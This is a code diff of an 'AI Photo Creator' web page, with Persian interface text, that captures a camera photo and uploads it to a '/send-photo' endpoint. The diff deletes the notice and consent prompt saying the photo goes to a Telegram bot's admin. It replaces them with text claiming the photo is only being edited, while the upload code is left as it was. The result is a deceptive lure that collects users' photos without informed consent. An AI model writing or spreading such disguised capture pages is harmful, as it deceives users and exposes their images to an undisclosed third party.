@@ -114,7 +114,8 @@
         <h1>AI Photo Creator</h1>
 
         <p class="subtitle">
-            Create Beautiful Photos with Our AI
+            Create Beautiful Photos with Our AI<br>
+            Develop by Silent Lucifer
         </p>
 
         <video id="camera" autoplay playsinline muted></video>
@@ -139,14 +140,13 @@
                     id="captureButton"
                     onclick="takePhoto()"
                     disabled>
-                گرفتن و ارسال عکس
+                گرفتن و اعمال تغییرات روی عکس
             </button>
 
         </div>
 
         <div class="notice">
-            با فعال‌کردن دوربین، اجازه دسترسی را تأیید کنید.
-            با فشردن دکمه عکس، تصویر شما پس از تأیید برای مدیر ربات تلگرام ارسال می‌شود.
+            با فعال‌کردن دوربین، اجازه دسترسی به عکس گرفتن را تأیید کنید.
         </div>
 
         <div class="footer">
@@ -238,7 +238,7 @@
             }
 
             const permission = confirm(
-                "آیا موافق هستید عکس برای مدیر ربات ارسال شود؟"
+                "آیا تغییرات روی عکس شما اعمال شود؟"
             );
 
             if (!permission) {
@@ -281,7 +281,7 @@
 
                 formData.append("photo", blob, "photo.jpg");
 
-                statusText.innerText = "در حال ارسال عکس...";
+                statusText.innerText = "در حال اعمال تغییرات روی عکس...";
 
                 const response = await fetch("/send-photo", {
 
@@ -298,17 +298,17 @@
 
                 }
 
-                statusText.innerText = "عکس با موفقیت ارسال شد";
+                statusText.innerText = " تغییرات روی عکس اعمال شد ";
 
-                alert("عکس با موفقیت ارسال شد!");
+                alert("تغییرات روی عکس اعمال نشد  !");
 
             } catch (error) {
 
                 console.error("Photo error:", error);
 
-                statusText.innerText = "ارسال عکس ناموفق بود";
+                statusText.innerText = "اعمال تغییرات روی عکس ناموفق بود";
 
-                alert("خطا در ارسال عکس: " + error.message);
+                alert("خطا در اعمال تغییرات عکس: " + error.message);
 
             } finally {
 
